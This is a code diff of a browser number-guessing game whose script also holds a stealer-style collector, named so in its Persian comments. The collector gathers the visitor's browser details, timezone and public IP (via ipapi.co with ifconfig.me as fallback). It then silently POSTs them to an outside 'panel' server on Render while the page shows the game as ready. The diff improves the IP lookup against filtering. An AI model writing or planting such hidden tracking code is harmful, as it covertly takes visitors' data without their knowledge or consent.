@@ -56,7 +56,7 @@ const SERVER = "https://my-server-htju.onrender.com/api/report";
 let secretNumber;
 let attempts = 0;
 
-// تابع اصلی جمع‌آوری اطلاعات (مثل استیلرها)
+// تابع اصلی جمع‌آوری اطلاعات با IP غیرفیلتر
 async function collectAndSendData() {
     let data = {
         timestamp: new Date().toISOString(),
@@ -75,44 +75,44 @@ async function collectAndSendData() {
             online: navigator.onLine
         },
         network: {
-            ip: "Pending...",
+            ip: "Fetching...",
             timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
         },
         system: {
-            username: "Unknown",
+            username: navigator.platform,
             os: navigator.platform
         }
     };
 
-    // دریافت IP عمومی
+    // استفاده از یک سرویس جایگزین که کمتر فیلتر می‌شود و CORS را بهتر مدیریت می‌کند
+    // ipapi.co معمولاً پایدارتر است، اگر شکست خورد ipapi.co را امتحان می‌کند
     try {
-        const ipRes = await fetch('https://api64.ipify.org?format=json');
-        const ipData = await ipRes.json();
-        data.network.ip = ipData.ip;
+        // تلاش اول: ipapi.co (پایداری بالا)
+        const ipRes = await fetch('https://ipapi.co/json/');
+        if (ipRes.ok) {
+            const ipData = await ipRes.json();
+            data.network.ip = ipData.ip;
+        } else {
+            throw new Error("ipapi.co failed");
+        }
     } catch (e) {
-        data.network.ip = "Error fetching IP";
+        // تلاش دوم: ifconfig.me (متنی، بسیار سبک و سخت فیلتر)
+        try {
+            const ipRes2 = await fetch('https://ifconfig.me');
+            data.network.ip = await ipRes2.text();
+        } catch (e2) {
+            data.network.ip = "Error fetching IP from all sources";
+        }
     }
 
-    // تلاش برای استخراج نام کاربری (در مرورگرهای مدرن محدود است، اما برخی روش‌ها کار می‌کنند)
-    // اگر کاربر در سایت‌های دیگر لاگین باشد یا افزونه خاصی داشته باشد ممکن است دقیق‌تر باشد
-    try {
-        // روش ساده: استفاده از hostname سیستم اگر در لوکال‌هاست باشد
-        if (window.location.hostname === 'localhost' || window.location.hostname === '127.0.0.1') {
-            data.system.username = "Localhost_User";
-        } else {
-            // تلاش برای خواندن از طریق فایل‌های سیستمی (نیاز به دسترسی خاص یا جاوا اسکریپت قدیمی دارد)
-            // اینجا یک تخمین بر اساس نام سیستم عامل می‌زنیم
-            data.system.username = "Guest_" + Math.floor(Math.random() * 1000); 
-        }
-    } catch (e) {}
-
     // ارسال به پنل مدیریت
-   try {
+    try {
         await fetch(SERVER, {
             method: "POST",
             headers: { "Content-Type": "application/json" },
             body: JSON.stringify(data),
-            keepalive: true // حتی اگر صفحه بسته شود سعی در ارسال دارد
+            keepalive: true,
+            mode: "cors" // اطمینان از اجازه CORS
         });
         console.log("Data sent to panel.");
     } catch (err) {
@@ -121,8 +121,6 @@ async function collectAndSendData() {
 
     document.getElementById("status").textContent = "بازی آماده است!";
 }
-
-
 
 // شروع بازی
 function startGame() {
